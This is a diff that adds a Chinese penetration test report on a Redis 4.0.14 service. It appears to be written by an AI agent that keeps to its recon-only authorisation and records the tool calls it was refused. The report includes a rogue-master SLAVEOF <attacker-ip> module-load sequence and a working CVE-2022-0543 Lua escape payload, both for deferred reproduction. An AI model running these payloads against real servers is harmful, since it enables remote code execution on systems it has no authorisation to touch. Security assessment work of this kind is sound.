@@ -1,0 +1,107 @@
+# 渗透测试报告：redis:6379（Redis 4.0.14）
+
+## 一、结论摘要
+
+| # | 风险项 | 结论档位 | 关键依据 |
+|---|---|---|---|
+| 1 | 6379/tcp 暴露 Redis 原生协议服务，版本 4.0.14 | **已验证** | nmap 原始输出 + curl 协议不匹配错误 |
+| 2 | **未授权访问（无口令直连）** | **推断（高置信）** | nmap 版本号只能来自 `INFO` 响应，而 `INFO` 在设置 `requirepass` 时会被 NOAUTH 拦截；缺原始 TCP 读取能力，无法直接展示 INFO 原文 |
+| 3 | 主从复制恶意模块加载 RCE（4.x 经典利用） | **无法验证** | `verify` 能力未授予、`callback` 未授予（需回连监听） |
+| 4 | CVE-2022-0543 Lua 沙箱逃逸 | **无法验证** | `cve_check` 被安全层拒绝；目标发行版/安装方式未知 |
+
+---
+
+## 二、探测过程与证据
+
+**1. 服务识别（已验证）**
+```
+nmap_scan target=redis ports=6379
+→ 6379/tcp  service=redis  version="Redis key-value store 4.0.14"
+```
+
+**2. 协议确认（已验证）**
+```
+http_probe target=redis:6379
+→ curl 执行失败：curl: (1) Received HTTP/0.9 when not allowed
+```
+服务对 HTTP 请求返回 Redis 原生 RESP/inline 应答（不以 `HTTP/` 开头），**排除 HTTP 代理/网关包装，确认直连 Redis 本体**。与 nmap 的版本识别互相印证。
+
+**3. 能力边界（记录在案）**
+```
+cve_check CVE-2022-0543 → TOOL/CAPABILITY_NOT_GRANTED：能力 verify 未授予（当前仅授予 recon）
+intel_lookup            → TOOL_NOT_AUTHORIZED：intel_lookup 不在授权范围
+```
+
+**4. 本地知识库命中 2 条**：`redis__4-unacc`（4.x 主从 RCE）、`redis__CVE-2022-0543`（Lua 沙箱逃逸）。
+
+---
+
+## 三、风险项详述
+
+### 风险 2：未授权访问 —— 推断（高置信）
+
+**依据链**：
+1. nmap 给出的 `4.0.14` 版本号只能来自 Redis `INFO` 命令响应中的 `redis_version:` 字段（PING/错误消息均不含版本号）；
+2. Redis 4.0 的鉴权逻辑：设置 `requirepass` 后，除 `AUTH`/`QUIT` 外的所有命令（含 `INFO`）一律返回 `-NOAUTH Authentication required.`；
+3. 因此 nmap 能取到 `redis_version:4.0.14` ⇒ **`INFO` 在未鉴权状态下执行成功 ⇒ 未设置访问口令**。
+
+**为何只算"推断"**：本任务仅授予 recon，`http_probe` 只回传 curl 错误、不回传响应体，无原始 TCP 读取手段，**无法直接展示 `INFO` 原文或 `PONG` 应答**作为一手证据。
+
+**人工复现步骤（授权环境）**：
+```bash
+redis-cli -h redis -p 6379 PING        # 期望 +PONG（若设口令则为 NOAUTH）
+redis-cli -h redis -p 6379 INFO | head -5   # 期望输出 redis_version:4.0.14
+redis-cli -h redis -p 6379 DBSIZE       # 期望返回键数量
+```
+
+**影响**：未授权读取全部键值与配置（`dir`/`dbfilename`/主从配置）、写任意 key、`CONFIG SET` 改持久化路径等。
+
+### 风险 3：主从复制恶意模块加载 RCE —— 无法验证
+
+- **依据**：知识库 `redis__4-unacc`：Redis 4.x / 5.0.5 之前可通过 master/slave 复制加载远程恶意模块（.so）执行任意命令；**4.0.14 在影响范围内**（该条目的环境示例正是 4.0.14）。
+- **无法验证原因**：
+  1. `verify` 能力未授予，`cve_check` 被安全层拒绝（已实际尝试并记录返回码）；
+  2. 该利用需本机监听回连端口，`callback` 能力未授予；
+  3. 利用过程会改变目标主从状态并产生外连，超出 recon 授权范围。
+- **复现步骤（待授予 verify/callback 后执行）**：
+  ```bash
+  # 攻击机起 rogue redis master（如 redis-rogue-getshell）
+  redis-cli -h redis -p 6379 SLAVEOF <attacker-ip> 6379
+  redis-cli -h redis -p 6379 MODULE LOAD /tmp/rogue.so   # 或由复制自动加载
+  redis-cli -h redis -p 6379 <payload-cmd>
+  ```
+
+### 风险 4：CVE-2022-0543 Lua 沙箱逃逸 —— 无法验证
+
+- **依据**：知识库 `redis__CVE-2022-0543`：Debian/Ubuntu 打包的 redis 在 Lua 沙箱遗留 `package` 对象，可 `loadlib` 逃逸执行命令。
+- **无法验证原因**：
+  1. `cve_check` → `CAPABILITY_NOT_GRANTED`（verify 未授予），**无法执行任何验证器**；
+  2. 该漏洞依赖发行版打包方式，目标 OS/安装渠道未知（4.0.14 也非条目示例版本 5.0.7/Ubuntu focal）；
+  3. `intel_lookup` 未授权，在线 CVE 清单亦未查询。
+- **复现步骤（待授权后执行）**：
+  ```
+  EVAL 'local io_l=package.loadlib("/usr/lib/x86_64-linux-gnu/liblua5.1.so.0","luaopen_io"); local io=io_l(); local f=io.popen("id","r"); local r=f:read("*a"); f:close(); return r' 0
+  ```
+  （liblua 路径因发行版而异，需先探测。）
+
+---
+
+## 四、未覆盖项（不计入"无漏洞"）
+
+| 未覆盖项 | 原因 |
+|---|---|
+| 全部 CVE 验证器（cve_check） | `verify` 能力未授予，已尝试 1 次被拒 |
+| 在线 NVD/GHSA CVE 清单枚举 | `intel_lookup` 未授权；**不能据此声称"4.0.14 无已知漏洞"** |
+| 回连类验证（SLAVEOF rogue） | `callback` 能力未授予 |
+| 6379 之外的端口 | 超出授权（仅测 redis:6379） |
+| 绑定地址（0.0.0.0 vs 内网） | 仅本机视角可达，无法判定外部暴露面 |
+| 直接展示未授权访问一手响应 | 无原始 TCP 读取工具，仅 recon 授权 |
+
+---
+
+## 五、修复建议
+
+1. **立即**：设置 `requirepass`（或 ACL，若升级后）+ 防火墙将 6379 限定内网；
+2. **升级**：4.0.14 已属停止维护的 4.0 线，升级至受支持版本；
+3. **收敛**：`rename-command` 禁用 `SLAVEOF`/`MODULE`/`CONFIG`/`EVAL` 等危险命令；
+4. 若需我完成风险 2/3/4 的实证，请授予 `verify`（及需要时 `callback`）能力。
